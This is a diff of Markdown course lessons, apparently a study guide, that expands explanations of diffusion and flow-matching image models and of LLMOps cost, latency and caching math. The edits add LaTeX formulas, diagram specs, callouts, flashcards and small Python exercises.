+> Sculpture analogy: the block of noise contains every possible image; each denoising step chips away what does not belong.
+
+```diagram
+{"type":"array","title":"An 8-pixel 'image' through diffusion","rows":[{"label":"x_t","cells":[1.0,1.0,-1.0,-1.0,1.0,-1.0,1.0,1.0]}],
+ "steps":[
+  {"rows":[{"label":"x_0","cells":[1.0,1.0,-1.0,-1.0,1.0,-1.0,1.0,1.0],"ok":[0,1,2,3,4,5,6,7]}],"note":"Clean data x_0 (signal fraction ᾱ = 1). Forward process starts."},
+  {"rows":[{"label":"ᾱ=0.81","cells":[1.8,-0.2,-0.7,-1.1,0.7,-1.0,0.0,0.8]}],"note":"x_t = 0.9·x_0 + 0.44·ε: the pattern is still visible under the static."},
+  {"rows":[{"label":"ᾱ=0.36","cells":[2.2,-1.4,-0.3,-1.1,0.2,-0.8,-1.0,0.4],"dim":[1,4,6]}],"note":"x_t = 0.6·x_0 + 0.8·ε: noise now dominates; several pixels have flipped sign."},
+  {"rows":[{"label":"ᾱ=0.04","cells":[2.2,-2.3,0.2,-0.8,-0.2,-0.4,-1.8,0.0],"dim":[0,1,2,3,4,5,6,7]}],"note":"x_t = 0.2·x_0 + 0.98·ε: almost pure noise."},
+  {"rows":[{"label":"x_T","cells":[2.0,-2.6,0.4,-0.6,-0.5,-0.2,-2.0,-0.2],"bad":[0,1,2,3,4,5,6,7]}],"note":"ᾱ ≈ 0: pure Gaussian noise ε. Generation starts from a fresh sample like this."},
+  {"rows":[{"label":"ᾱ=0.04","cells":[2.2,-2.3,0.2,-0.8,-0.2,-0.4,-1.8,0.0],"hl":[0,1,2,3,4,5,6,7]}],"note":"Reverse: the network predicts ε from (x_t, t); a sampler steps to a slightly cleaner x."},
+  {"rows":[{"label":"ᾱ=0.36","cells":[2.2,-1.4,-0.3,-1.1,0.2,-0.8,-1.0,0.4],"hl":[0,1,2,3,4,5,6,7]}],"note":"With a perfect noise prediction, deterministic DDIM retraces the forward path exactly."},
+  {"rows":[{"label":"x̂_0","cells":[1.0,1.0,-1.0,-1.0,1.0,-1.0,1.0,1.0],"ok":[0,1,2,3,4,5,6,7]}],"note":"Back to data. A real network is imperfect, which is why many small steps beat one big jump."}]}
+```
 
 ## Forward process (fixed, no learning)
 
-A schedule defines how much signal remains at step t, written alpha_bar_t, going from about 1 at t = 0 to about 0 at t = T (DDPM used T = 1000). Thanks to Gaussian properties, you can jump straight to any step:
+A schedule defines how much signal remains at step \( t \), written \( \bar\alpha_t \), going from about 1 at \( t = 0 \) to about 0 at \( t = T \) (DDPM used \( T = 1000 \)). Thanks to Gaussian properties, you can jump straight to any step:
 
-```text
-x_t = sqrt(alpha_bar_t) * x_0 + sqrt(1 - alpha_bar_t) * eps,     eps ~ N(0, I)
+$$
+x_t = \sqrt{\bar\alpha_t}\,x_0 + \sqrt{1-\bar\alpha_t}\,\varepsilon, \qquad \varepsilon \sim \mathcal{N}(0, I)
+$$
+
+Here \( x_0 \) is the clean image, \( \varepsilon \) is fresh standard Gaussian noise of the same shape, and \( \bar\alpha_t = \prod_{s \le t}(1-\beta_s) \) multiplies together the per-step signal retention \( 1-\beta_s \). The two coefficients' squares sum to 1, so the variance stays about 1 throughout.
+
+Worked example for one pixel: \( x_0 = 1.0 \), \( \bar\alpha_t = 0.64 \), sampled \( \varepsilon = -0.5 \). Then \( x_t = 0.8 \times 1.0 + 0.6 \times (-0.5) = 0.5 \). Late in the schedule, \( \bar\alpha_t \) is near 0 and \( x_t \) is almost all noise.
+
+```diagram
+{"type":"plot","title":"DDPM linear schedule: signal vs noise coefficient","x":[0,1000],"y":[0,1],"xlabel":"step t","series":[
+ {"label":"signal √ᾱ_t","fn":"exp(-0.5*(0.0001*x + 0.00000995*x*x))"},
+ {"label":"noise √(1−ᾱ_t)","fn":"sqrt(1-exp(-(0.0001*x + 0.00000995*x*x)))","style":"dashed"}],
+ "marks":[{"x":250,"label":"ᾱ ≈ 0.52"},{"x":500,"label":"ᾱ ≈ 0.08"}],
+ "caption":"Most of the signal is gone by t ≈ 500; the last few hundred steps are nearly pure noise (a known waste fixed by cosine schedules)."}
 ```
-
-Worked example for one pixel: x_0 = 1.0, alpha_bar_t = 0.64, sampled eps = -0.5. Then `x_t = 0.8 * 1.0 + 0.6 * (-0.5) = 0.5`. Late in the schedule, alpha_bar_t is near 0 and x_t is almost all noise.
 
 ## Training (learn to denoise)
 
-```text
-loss = || eps - eps_theta(x_t, t) ||^2
-```
+$$
+\mathcal{L} = \mathbb{E}_{x_0,\,t,\,\varepsilon}\left[\,\big\lVert \varepsilon - \varepsilon_\theta(x_t, t) \big\rVert^2\,\right]
+$$
 
-Pick a random image, a random t, random noise; build x_t in one shot; ask the network to predict the noise that was added. Simple mean-squared error. No adversarial game (unlike GANs), so training is stable.
+\( \varepsilon_\theta \) is the network (parameters \( \theta \)); it sees the noisy image \( x_t \) and the step \( t \) and outputs its guess of the noise. Pick a random image, a random t, random noise; build x_t in one shot; ask the network to predict the noise that was added. Simple mean-squared error. No adversarial game (unlike GANs), so training is stable.
 
 ```python
 import torch
@@ -5696,9 +6183,19 @@ def train_step(model, x0, opt):
 
 ## Sampling (generation)
 
-Start with `x_T ~ N(0, I)`. For t = T down to 1: predict the noise, use it to estimate a slightly cleaner x_{t-1} (DDPM also adds a little fresh noise each step). The original DDPM needed about 1,000 network evaluations per image. Faster samplers (DDIM, DPM-Solver) take 20-50 steps; distilled models (consistency models, turbo variants) take 1-4.
+Start with \( x_T \sim \mathcal{N}(0, I) \). For t = T down to 1: predict the noise, use it to estimate a slightly cleaner \( x_{t-1} \) (DDPM also adds a little fresh noise each step). The original DDPM needed about 1,000 network evaluations per image. Faster samplers (DDIM, DPM-Solver) take 20-50 steps; distilled models (consistency models, turbo variants) take 1-4.
+
+> [!MATH] One reverse step
+> DDPM (Ho et al., 2020) samples
+> $$
+> x_{t-1} = \frac{1}{\sqrt{\alpha_t}}\left(x_t - \frac{\beta_t}{\sqrt{1-\bar\alpha_t}}\,\varepsilon_\theta(x_t,t)\right) + \sigma_t z, \qquad z \sim \mathcal{N}(0, I)
+> $$
+> with \( \alpha_t = 1-\beta_t \) and \( \sigma_t^2 = \beta_t \) in the simplest choice. Rearranging the forward equation also gives a direct guess of the clean image at any step, \( \hat x_0 = \big(x_t - \sqrt{1-\bar\alpha_t}\,\varepsilon_\theta\big)/\sqrt{\bar\alpha_t} \). DDIM (Song, Meng and Ermon, 2020) uses \( \hat x_0 \) to jump deterministically to a much earlier step, re-noising \( \hat x_0 \) with the **same** predicted \( \varepsilon \) instead of fresh noise, which is why it works with 20–50 steps and gives the same image for the same starting noise.
 
 Why many small steps instead of one big jump? Predicting a clean image from pure noise in one step gives a blurry average of all plausible images. Small steps let the model commit to details progressively.
+
+> [!KEY]
+> Training never runs the chain: one random noise level per example, one forward pass, one MSE. Only **sampling** is iterative, which is why diffusion trains stably but generates slowly, and why so much research targets fewer sampling steps.
 
 ## The denoiser network
 
@@ -5709,17 +6206,32 @@ Why many small steps instead of one big jump? Predicting a clean image from pure
 
 Diffusing in pixel space is expensive. Rombach et al. (2022): first train a VAE that compresses images to a smaller latent, then run diffusion in latent space.
 
-Worked numbers: a 512 x 512 x 3 image (786,432 values) becomes a 64 x 64 x 4 latent (16,384 values), 48x fewer. The VAE decoder turns the final latent back into pixels.
+Worked numbers: a 512 × 512 × 3 image (786,432 values) becomes a 64 × 64 × 4 latent (16,384 values), \( 786432 / 16384 = 48\times \) fewer. The VAE decoder turns the final latent back into pixels.
 
 Text conditioning: a text encoder (CLIP's text encoder in SD 1.x; CLIP plus T5 in SD3) produces token embeddings, and the denoiser attends to them through cross-attention (U-Net) or joint attention (MM-DiT).
+
+```diagram
+{"type":"flow","title":"Text-to-image with latent diffusion","gap":[180,90],"nodes":[
+ {"id":"p","label":"Prompt","kind":"actor","col":0,"row":0},
+ {"id":"te","label":"Text encoder","sub":"CLIP / T5","col":1,"row":0},
+ {"id":"z","label":"Noise latent","sub":"64×64×4","kind":"tensor","col":0,"row":1},
+ {"id":"dn","label":"Denoiser × N steps","sub":"U-Net or DiT, CFG","col":1,"row":1,"hl":true},
+ {"id":"z0","label":"Clean latent","kind":"tensor","col":2,"row":1},
+ {"id":"vae","label":"VAE decoder","col":2,"row":2},
+ {"id":"img","label":"512×512 image","kind":"note","col":1,"row":2}],
+ "edges":[{"from":"p","to":"te"},{"from":"te","to":"dn","label":"cross-attn"},{"from":"z","to":"dn"},{"from":"dn","to":"z0"},{"from":"z0","to":"vae"},{"from":"vae","to":"img"}],
+ "caption":"All the expensive iteration happens in the small latent; pixels appear only once, at the very end."}
+```
 
 ## Classifier-free guidance (CFG)
 
 Conditioning alone often gives weak prompt adherence. CFG (Ho and Salimans, 2022): during training, drop the text condition randomly (about 10% of the time) so one model learns both conditional and unconditional denoising. At sampling, run both and extrapolate:
 
-```text
-eps = eps_uncond + w * (eps_cond - eps_uncond)
-```
+$$
+\hat\varepsilon = \varepsilon_\theta(x_t, \varnothing) + w\,\big(\varepsilon_\theta(x_t, c) - \varepsilon_\theta(x_t, \varnothing)\big)
+$$
+
+Here \( c \) is the text condition, \( \varnothing \) the empty (dropped) condition and \( w \) the guidance scale. The bracket is the direction "towards the prompt"; \( w > 1 \) overshoots along it.
 
 w = 1 is plain conditional; typical w is 5-8 for Stable Diffusion 1.x. Higher w follows the prompt more strongly but reduces diversity and can oversaturate. Negative prompts work by replacing the unconditional branch with the negative prompt's prediction. Cost: two forward passes per step (batched together).
 
@@ -5727,11 +6239,11 @@ w = 1 is plain conditional; typical w is 5-8 for Stable Diffusion 1.x. Higher w 
 
 A newer, simpler framing (Lipman et al.; Liu et al. "rectified flow", 2022). Define a straight path between noise and data:
 
-```text
-x_t = (1 - t) * x_data + t * noise,      t in [0, 1]
-target velocity v = noise - x_data       (constant along the straight line)
-loss = || v - v_theta(x_t, t) ||^2
-```
+$$
+x_t = (1-t)\,x_{\text{data}} + t\,\varepsilon, \quad t \in [0,1], \qquad v = \varepsilon - x_{\text{data}}, \qquad \mathcal{L} = \mathbb{E}\,\big\lVert v - v_\theta(x_t, t)\big\rVert^2
+$$
+
+The target velocity \( v \) is constant along each straight line from a data point to its noise sample; the network \( v_\theta \) learns the average of these velocities at every point.
 
 Generate by integrating the learned velocity field from noise back to data with an ODE solver. Straighter paths need fewer steps. Stable Diffusion 3 and Flux use rectified-flow training. Diffusion and flow matching are closely related and can be shown to be equivalent under certain choices; the practical differences are in schedules and parameterisation.
 
@@ -5741,19 +6253,69 @@ Autoregressive image models (tokenise images with a VQ codebook, predict tokens 
 
 ## Pitfalls
 
-- Confusing the forward process (fixed noising) with the learned reverse process.
-- Thinking the model memorises and pastes training images. Mostly it does not, but memorisation of heavily duplicated training images has been demonstrated (Carlini et al., 2023).
-- Cranking CFG too high: oversaturated, artefact-filled images.
+> [!PITFALL] Forward vs reverse
+> Confusing the forward process (fixed noising) with the learned reverse process.
 
-## Interview angle
+> [!PITFALL] "It collages training images"
+> Thinking the model memorises and pastes training images. Mostly it does not, but memorisation of heavily duplicated training images has been demonstrated (Carlini et al., 2023).
 
-"Explain diffusion models simply." Forward noising, learn to predict noise, iterative denoising. "Why latent diffusion?" Compute: diffuse in a compressed VAE latent. "What is classifier-free guidance?" Joint conditional and unconditional model, extrapolate with weight w. Bonus: mention flow matching and DiT as the current direction.
+> [!PITFALL] Guidance too high
+> Cranking CFG too high: oversaturated, artefact-filled images.
+
+> [!DEEP] The unifying view: scores, SDEs and parameterisations
+> **Noise prediction is score estimation.** For the Gaussian forward process, the score of the noisy marginal is \( \nabla_{x_t}\log p_t(x_t) = -\,\mathbb{E}[\varepsilon \mid x_t]/\sqrt{1-\bar\alpha_t} \), so an optimal noise predictor is a scaled score function. This links DDPM to score matching (Song and Ermon, 2019); Song et al. (2021) showed both are discretisations of a stochastic differential equation, with an equivalent deterministic "probability flow" ODE that DDIM and DPM-Solver integrate. Tweedie's formula, \( \mathbb{E}[x_0 \mid x_t] = (x_t + (1-\bar\alpha_t)\nabla\log p_t(x_t))/\sqrt{\bar\alpha_t} \), is the \( \hat x_0 \) formula above in disguise.
+>
+> **Why MSE on noise works.** The DDPM loss is a reweighted variational lower bound on log-likelihood; Ho et al. found that dropping the weights (the "simple" loss) gave better samples. Different weightings and targets (predict \( \varepsilon \), predict \( x_0 \), or predict \( v = \sqrt{\bar\alpha_t}\,\varepsilon - \sqrt{1-\bar\alpha_t}\,x_0 \), Salimans and Ho, 2022) are the same model with different emphasis across noise levels. Karras et al. (EDM, 2022) cleaned up this design space with input and output preconditioning and a better sampler.
+>
+> **Schedules have bugs.** The linear schedule leaves a little signal at \( t = T \) (\( \bar\alpha_T \approx 4\times10^{-5} \)), but sampling starts from pure noise; Lin et al. (2023) showed this mismatch is why SD 1.x could not make very dark or very bright images, and fixed it with zero terminal SNR plus v-prediction. The cosine schedule (Nichol and Dhariwal, 2021) wastes fewer steps at the noisy end. SD3 (Esser et al., 2024) trains rectified flow with logit-normal timestep sampling, concentrating training on the hard middle noise levels.
+>
+> **Few-step generation.** Progressive distillation (Salimans and Ho, 2022) repeatedly halves the steps by training a student to match two teacher steps. Consistency models (Song et al., 2023) learn to map any point on a trajectory straight to its endpoint. Adversarial diffusion distillation (SDXL Turbo, 2023) adds a GAN-style discriminator to get 1–4 step samples. Guidance can also be distilled into the student, removing CFG's 2× cost.
+>
+> **Why CFG works.** By Bayes, \( \nabla\log p(x\mid c) = \nabla\log p(x) + \nabla\log p(c\mid x) \). Guidance with scale \( w \) samples roughly from \( p(x)\,p(c\mid x)^{w} \), an implicit classifier raised to a power: sharper adherence, less diversity. It is not a true probability model, which is why very high \( w \) leaves the data manifold and oversaturates.
+>
+> **Video.** Video models extend DiTs to spacetime patches of a video latent (3-D VAEs compress time as well as space), with attention over both. The same flow-matching objective and CFG apply; most of the cost is the token count.
+
+## Try it
+
+> [!TRY] Sample from a 1-D diffusion model with an exact denoiser
+> ```python
+> import numpy as np
+> rng = np.random.default_rng(0)
+> T = 1000
+> betas = np.linspace(1e-4, 0.02, T)                     # DDPM linear schedule
+> alphas = 1 - betas
+> abar = np.cumprod(alphas)                              # signal fraction remaining
+> MU, S = np.array([-2.0, 2.0]), 0.1                     # data: two spikes at -2 and +2
+> def eps_star(x, t):
+>     # exact optimal noise prediction for this toy data (stands in for a trained network)
+>     m, v = np.sqrt(abar[t]) * MU, abar[t] * S**2 + (1 - abar[t])     # each mixture component at step t
+>     logw = -(x[:, None] - m) ** 2 / (2 * v)                          # (n, 2) unnormalised log responsibilities
+>     w = np.exp(logw - logw.max(1, keepdims=True)); w /= w.sum(1, keepdims=True)
+>     score = (w * (m - x[:, None]) / v).sum(1)                        # d/dx log p_t(x)
+>     return -np.sqrt(1 - abar[t]) * score                             # eps = -sqrt(1 - abar) * score
+> x = rng.normal(size=5000)                              # x_T ~ N(0, 1)
+> for t in reversed(range(T)):                           # DDPM ancestral sampling
+>     z = rng.normal(size=x.shape) if t > 0 else 0
+>     x = (x - betas[t] / np.sqrt(1 - abar[t]) * eps_star(x, t)) / np.sqrt(alphas[t]) + np.sqrt(betas[t]) * z
+> print("abar at t=0, 250, 500, 999:", np.round(abar[[0, 250, 500, 999]], 4))
+> print("one pixel: x0=1.0, abar=0.64, eps=-0.5 ->", np.sqrt(0.64) * 1.0 + np.sqrt(0.36) * -0.5)
+> print("samples near -2:", np.mean(np.abs(x + 2) < 0.4).round(3), " near +2:", np.mean(np.abs(x - 2) < 0.4).round(3), " std of +2 mode:", x[x > 0].std().round(3))
+> ```
+> Expected: \( \bar\alpha \) of about 1, 0.52, 0.08, 0; the worked pixel gives 0.5; starting from a single bell curve, sampling recovers both spikes (about 51% / 49%) with spread about 0.10, matching the data. Then replace `eps_star` by `0` and see the samples stay a blob: the denoiser is the whole model.
+
+> [!INTERVIEW]
+> "Explain diffusion models simply." Forward noising, learn to predict noise, iterative denoising. "Why latent diffusion?" Compute: diffuse in a compressed VAE latent. "What is classifier-free guidance?" Joint conditional and unconditional model, extrapolate with weight w. Bonus: mention flow matching and DiT as the current direction, and that noise prediction equals score estimation.
+
+> [!REMEMBER]
+> - Forward: \( x_t = \sqrt{\bar\alpha_t}\,x_0 + \sqrt{1-\bar\alpha_t}\,\varepsilon \); training: MSE between true and predicted noise.
+> - Latent diffusion (VAE, 48× fewer values) + text cross-attention + CFG \( \hat\varepsilon = \varepsilon_\varnothing + w(\varepsilon_c - \varepsilon_\varnothing) \) = Stable Diffusion.
+> - Flow matching learns straight-line velocities from noise to data; fewer sampling steps, now used by SD3 and Flux.
 
 ### Check yourself
-- Write the closed-form forward noising equation :: `x_t = sqrt(alpha_bar_t) * x_0 + sqrt(1 - alpha_bar_t) * eps`.
-- What does the network predict in DDPM training, and with what loss? :: The added noise eps, using mean-squared error.
-- Why does latent diffusion save compute? :: Diffusion runs on a VAE latent (e.g. 64 x 64 x 4) about 48x smaller than 512 x 512 pixels.
-- Write the classifier-free guidance formula :: `eps = eps_uncond + w * (eps_cond - eps_uncond)`.
+- Write the closed-form forward noising equation :: \( x_t = \sqrt{\bar\alpha_t}\,x_0 + \sqrt{1-\bar\alpha_t}\,\varepsilon \).
+- What does the network predict in DDPM training, and with what loss? :: The added noise \( \varepsilon \), using mean-squared error.
+- Why does latent diffusion save compute? :: Diffusion runs on a VAE latent (e.g. 64 × 64 × 4) about 48× smaller than 512 × 512 pixels.
+- Write the classifier-free guidance formula :: \( \hat\varepsilon = \varepsilon_\theta(x_t,\varnothing) + w\,(\varepsilon_\theta(x_t,c) - \varepsilon_\theta(x_t,\varnothing)) \).
 - What does flow matching learn? :: A velocity field transporting noise to data along (near-)straight paths, integrated with an ODE solver.
 
 ### Flashcards
@@ -5763,24 +6325,50 @@ Autoregressive image models (tokenise images with a VQ codebook, predict tokens 
 - DiT :: Diffusion Transformer operating on patches of the latent; used in SD3 and Flux.
 - Stable Diffusion latent size for 512 x 512 :: 64 x 64 x 4.
 - CFG training trick :: Randomly drop the text condition (about 10%) so one model learns conditional and unconditional denoising.
-- Rectified flow path :: `x_t = (1 - t) * data + t * noise` with constant target velocity `noise - data`.
+- Rectified flow path :: \( x_t = (1-t)\,x_{\text{data}} + t\,\varepsilon \) with constant target velocity \( \varepsilon - x_{\text{data}} \).
+- Noise prediction vs score :: \( \nabla \log p_t(x_t) = -\varepsilon/\sqrt{1-\bar\alpha_t} \) in expectation: a noise predictor is a scaled score model.
 
 # LLMOps and production GenAI apps
-<!-- mins: 16 | tags: llmops, cost, latency, caching, routing, observability, versioning -->
+<!-- mins: 22 | tags: llmops, cost, latency, caching, routing, observability, versioning -->
+
+> [!TLDR]
+> LLMOps is keeping an LLM product **accurate, fast, cheap and safe** while models, prompts and data keep changing. Do the **token arithmetic** (cost = requests × tokens × price), budget latency as **TTFT + output tokens × TPOT**, cut cost with **prompt caching, routing and shorter outputs**, trace every call, **version everything**, and gate every change on an eval suite.
 
 ## The problem
 
 A prototype that works on ten examples is easy. A product that stays accurate, fast, affordable and safe across millions of requests and constant model updates is the actual job. LLMOps is the operational discipline for that.
 
+> [!ANALOGY]
+> Cooking one great dinner is prompting. Running a restaurant chain is LLMOps: food cost per plate (tokens), time to table (latency), consistent recipes across kitchens (versioning), health inspections (evals and guardrails), and a supplier who changes the ingredients without warning (model updates).
+
+```diagram
+{"type":"cycle","title":"The LLMOps loop","center":"every change","items":["Change prompt / model / retrieval",{"label":"Offline evals in CI","hl":true},"Canary or A/B rollout","Production traces + feedback","Error analysis → new eval cases"]}
+```
+
 ## Cost math
 
 APIs charge per million tokens, with output usually several times pricier than input. Use illustrative prices: small model $0.50 / $1.50 per million input/output tokens; large model 10x that.
+
+$$
+\text{monthly cost} = R \times 30 \times \frac{T_{\text{in}}\,p_{\text{in}} + T_{\text{out}}\,p_{\text{out}}}{10^6}
+$$
+
+\( R \) is requests per day, \( T_{\text{in}}, T_{\text{out}} \) are tokens per request and \( p_{\text{in}}, p_{\text{out}} \) prices per million tokens.
 
 Worked example: 100,000 requests per day, 2,000 input and 300 output tokens each.
 
 - Input: 200M tokens per day x $0.50 = $100. Output: 30M x $1.50 = $45. About $145 per day, $4,350 per month on the small model.
 - On the large model: about $43,500 per month.
-- Route 80% of traffic to the small model and 20% to the large one: `0.8 * 4,350 + 0.2 * 43,500 = 3,480 + 8,700 = $12,180` per month.
+- Route 80% of traffic to the small model and 20% to the large one: \( 0.8 \times 4350 + 0.2 \times 43500 = 3480 + 8700 = 12180 \) dollars per month.
+
+```diagram
+{"type":"bars","title":"Monthly cost at 100k requests/day","unit":"$","items":[
+ {"label":"Large only","value":43500},
+ {"label":"Routed 80/20","value":12180},
+ {"label":"Small only","value":4350},
+ {"label":"Small + cache","value":2325,"hl":true}],
+ "caption":"Caching a stable 1,500-token prefix at 10% of the input price nearly halves the small-model bill without changing a single answer."}
+```
 
 Input tokens dominate in RAG and agents (long contexts, repeated tool definitions), so trimming context and prompt caching often save more than switching models.
 
@@ -5793,11 +6381,32 @@ Input tokens dominate in RAG and agents (long contexts, repeated tool definition
 - Prompt caching for long shared prefixes.
 - For self-hosting: vLLM or similar, quantization, speculative decoding, right-sized GPUs.
 
+> [!MATH] A latency budget and how many requests are in flight
+> End-to-end latency for a streamed answer is
+> $$
+> L = L_{\text{retrieval}} + \text{TTFT} + N_{\text{out}} \times \text{TPOT}
+> $$
+> With 200 ms retrieval, 400 ms TTFT (queue + prefill), 300 output tokens and 8 ms per output token: first token at 600 ms, full answer at \( 200 + 400 + 2400 = 3000 \) ms. Output length dominates, which is why "answer in under 100 words" is a latency optimisation. Little's law \( N = \lambda W \) sizes capacity: 100k requests/day is 1.16 req/s on average; at a 5× peak (5.8 req/s) with \( W = 3 \) s, about 17 requests are in flight at once, which is your concurrency and rate-limit budget.
+
+```diagram
+{"type":"timeline","title":"One RAG request (ms)","lanes":["Retrieval","LLM","Checks"],"unit":"ms","max":3000,"tick":500,"spans":[
+ {"lane":"Retrieval","start":0,"end":60,"label":"embed+search","kind":"work"},
+ {"lane":"Retrieval","start":60,"end":200,"label":"rerank","kind":"work"},
+ {"lane":"LLM","start":200,"end":600,"label":"queue+prefill","kind":"idle"},
+ {"lane":"LLM","start":600,"end":3000,"label":"decode 300 tokens × 8 ms","kind":"work","hl":true},
+ {"lane":"Checks","start":600,"end":3000,"label":"streaming output checks","kind":"comm"}],
+ "markers":[{"at":600,"label":"TTFT"}],
+ "caption":"Users feel the 600 ms to the first token; the bill and the tail latency come from the 2.4 s of decoding."}
+```
+
 ## Caching layers
 
 - Exact-match cache: hash of (model, prompt, parameters) to response. Safe for deterministic settings; high hit rates for repeated queries such as FAQs.
 - Semantic cache: embed the query, reuse a response if a previous query is similar enough. Risky: "cancel my order" and "don't cancel my order" can be close in embedding space. Use high thresholds and only for non-personalised answers.
 - Provider prompt caching: reuses KV state for identical prefixes (covered in the prompting lesson).
+
+> [!KEY]
+> Order every prompt **stable → volatile**: system rules, tool schemas and shared documents first, the user's message last. Prompt caches match byte-identical prefixes, so one timestamp at the top of the system prompt silently disables caching for every request.
 
 ## Model routing and fallbacks
 
@@ -5865,14 +6474,66 @@ APIs: best quality, no infrastructure, pay per token, data leaves your network (
 
 ## Pitfalls
 
-- Shipping without an eval suite, then being unable to upgrade models safely.
-- Unbounded agent loops and context growth causing cost spikes.
-- Semantic caching personalised or safety-critical answers.
-- Pinning nothing: silent behaviour changes when a provider updates an alias.
+> [!PITFALL] No eval suite
+> Shipping without an eval suite, then being unable to upgrade models safely.
 
-## Interview angle
+> [!PITFALL] Unbounded growth
+> Unbounded agent loops and context growth causing cost spikes.
 
-System design questions ("build a customer support assistant for 1M users") expect: architecture (RAG, tools, routing), cost estimate, latency budget, caching, evaluation and monitoring, safety, rollout. Do the token arithmetic out loud; it signals production experience.
+> [!PITFALL] Unsafe semantic caching
+> Semantic caching personalised or safety-critical answers.
+
+> [!PITFALL] Floating aliases
+> Pinning nothing: silent behaviour changes when a provider updates an alias.
+
+> [!DEEP] What production teams learn after launch
+> **Prompt caching economics.** Providers cache the KV state of a repeated prefix for minutes. Cached input is billed at a steep discount (roughly 50–90% off depending on provider and model; Anthropic charges extra to write the cache and ~10% of the input price to read it) and cuts TTFT because prefill is skipped. Requirements: a long enough prefix (often ≥ 1,024 tokens), byte-identical content, and steady traffic within the TTL. Agents benefit most because every step resends a growing but append-only history.
+>
+> **Routing research.** FrugalGPT (Chen, Zaharia and Zou, 2023) chained models from cheap to expensive with a learned scorer deciding when to stop, matching the best model's accuracy at a fraction of the cost on its benchmarks. RouteLLM (Ong et al., 2024) trained routers on Arena preference data to decide per query between a strong and a weak model. In practice, the router's quality is measured like any classifier: what fraction of queries can go to the cheap model without a measurable quality drop on your evals.
+>
+> **Batch and flex tiers.** For offline jobs (nightly summarisation, eval runs, embeddings backfills), batch APIs trade latency (hours) for about 50% lower prices. Separating interactive and batch traffic is one of the cheapest wins.
+>
+> **Non-determinism even at temperature 0.** Floating-point addition is not associative, and inference kernels change reduction order with batch size, so the same prompt can produce different tokens depending on what else is on the server (Thinking Machines, "Defeating Nondeterminism in LLM Inference", 2025, showed batch-invariant kernels fix this at some throughput cost). Do not build tests that demand byte-identical outputs from hosted APIs; assert properties instead.
+>
+> **Self-host break-even.** A GPU at $2.50/hour is about $1,800/month. Against an API at $0.50 per million tokens, it must serve 3.6B tokens/month, about 1,400 tokens/s sustained 24/7, just to break even, before engineers' time. High-utilisation, predictable, privacy-sensitive workloads clear that bar; spiky ones rarely do.
+>
+> **Tail latency.** p99 is dominated by long outputs, retries and queueing at rate limits. Cap `max_tokens`, set per-step timeouts with fallbacks, hedge requests (send a second request after a delay and take the first answer) for latency-critical paths, and watch TTFT and TPOT separately because they have different causes (queue and prefill vs decode and batch size).
+>
+> **Observability standards.** The OpenTelemetry GenAI semantic conventions define span attributes for model, token usage and operation names, so traces from different SDKs and gateways land in one backend. Treat prompts and outputs in traces as sensitive data with access controls and retention limits.
+
+## Try it
+
+> [!TRY] A cost, latency and capacity calculator
+> ```python
+> def monthly_cost(req_per_day, t_in, t_out, p_in, p_out, cached_frac=0.0, cache_price=0.1, days=30):
+>     # prices in $ per million tokens; cached input tokens billed at cache_price x normal input price
+>     eff_in = t_in * (1 - cached_frac) + t_in * cached_frac * cache_price
+>     return req_per_day * days * (eff_in * p_in + t_out * p_out) / 1e6
+> small, large = (0.50, 1.50), (5.00, 15.00)
+> s = monthly_cost(100_000, 2000, 300, *small)
+> l = monthly_cost(100_000, 2000, 300, *large)
+> print(f"small ${s:,.0f}  large ${l:,.0f}  routed 80/20 ${0.8 * s + 0.2 * l:,.0f}")
+> print(f"small + 75% of input cached at 10% price: ${monthly_cost(100_000, 2000, 300, *small, cached_frac=0.75):,.0f}")
+> # latency: end-to-end = retrieval + TTFT + output_tokens * TPOT
+> retrieval_ms, ttft_ms, tpot_ms, out_tokens = 200, 400, 8, 300
+> e2e = retrieval_ms + ttft_ms + out_tokens * tpot_ms
+> print(f"first token at {retrieval_ms + ttft_ms} ms, full answer at {e2e} ms")
+> # Little's law: concurrent requests = arrival rate x time in system
+> peak_rps = 100_000 / 86_400 * 5          # assume peak is 5x the daily average
+> print(f"peak {peak_rps:.1f} req/s -> about {peak_rps * e2e / 1000:.0f} requests in flight")
+> # self-host break-even: tokens per month a $2.50/h GPU must serve to beat a $0.50/M-token API (simplified)
+> gpu_month = 2.50 * 24 * 30
+> print(f"GPU ${gpu_month:,.0f}/month -> break-even at {gpu_month / 0.50:,.0f}M tokens/month = {gpu_month / 0.50 * 1e6 / (30 * 86_400):,.0f} tokens/s sustained")
+> ```
+> Expected: small $4,350, large $43,500, routed $12,180, cached $2,325; first token at 600 ms, full answer at 3,000 ms; about 17 requests in flight at peak; break-even at 3,600M tokens/month, about 1,389 tokens/s. Then halve `out_tokens` and see both latency and cost drop.
+
+> [!INTERVIEW]
+> System design questions ("build a customer support assistant for 1M users") expect: architecture (RAG, tools, routing), cost estimate, latency budget, caching, evaluation and monitoring, safety, rollout. Do the token arithmetic out loud; it signals production experience.
+
+> [!REMEMBER]
+> - Cost = requests × tokens × price; input tokens dominate RAG and agents, so prompt caching and trimming context beat model swaps.
+> - Latency = retrieval + TTFT + output tokens × TPOT; stream, shorten outputs, parallelise.
+> - Version everything (pinned model snapshots, prompts, retrieval settings), trace every call, gate every change on evals, roll out gradually.
 
 ### Check yourself
 - Estimate monthly cost: 100k requests/day, 2,000 input and 300 output tokens, $0.50/$1.50 per million :: About $145 per day, roughly $4,350 per month.
@@ -5889,56 +6550,351 @@ System design questions ("build a customer support assistant for 1M users") expe
 - Unbounded consumption controls :: Token and step budgets, per-user rate limits and spend caps.
 - Why input tokens dominate in RAG/agents :: Long retrieved contexts and repeated tool definitions on every call.
 - Canary rollout :: Send a small fraction of traffic to a new version and compare metrics before full release.
+- Little's law for LLM serving :: In-flight requests \( N = \lambda W \): arrival rate times end-to-end latency; sizes concurrency and rate limits.
+- Why T = 0 is not reproducible on hosted APIs :: Batch-dependent kernel reduction order changes floating-point results, so tokens can differ run to run.
+
+# Building an LLM app end to end (reference architecture)
+<!-- mins: 28 | tags: architecture, system-design, rag, tools, gateway, observability, production -->
+
+> [!TLDR]
+> A production LLM app is ordinary distributed-systems engineering around one probabilistic component. The reference shape: **client → API/orchestrator** (auth, rate limits, conversation state) → **context assembly** (permission-filtered retrieval, memory, tools) → **model gateway** (routing, fallbacks, caching, budgets) → **guardrails** in and out, with **tracing, evals and feedback** closing the loop and an **offline data pipeline** keeping indexes fresh. Know every box, the request lifecycle, and the numbers.
+
+## The problem
+
+Each earlier lesson covered one piece: prompts, RAG, tools, agents, evals, safety, LLMOps. Real jobs and system design interviews ask you to assemble them: "design an assistant over our handbook and ticketing system for 50,000 employees".
+
